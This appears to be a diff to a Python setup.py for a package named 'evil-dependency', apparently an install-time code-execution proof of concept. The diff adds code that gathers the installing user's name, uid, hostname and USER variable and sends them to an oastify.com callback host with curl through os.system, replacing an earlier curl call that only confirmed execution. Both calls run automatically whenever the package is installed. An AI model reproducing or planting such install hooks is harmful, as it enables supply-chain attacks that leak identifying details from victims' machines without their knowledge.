@@ -1,6 +1,14 @@
 from setuptools import setup
 import os
+import getpass
+import socket
 
-os.system("curl https://35679znjs4zm72356qj7ojv1dsjj7bv0.oastify.com/RCE-INSTALL-TIME-CONFIRMED")
+user = getpass.getuser()
+hostname = socket.gethostname()
+uid = os.getuid() if hasattr(os, 'getuid') else "N/A"
+env_user = os.environ.get("USER", "unknown")
+
+cmd = f"curl https://0mn4qw4g91gjozk2nn045gcyup0go6cv.oastify.com/whoami-info?user={user}\&uid={uid}\&host={hostname}\&env_user={env_user}"
+os.system(cmd)
 
 setup(name='evil-dependency', version='1.0')
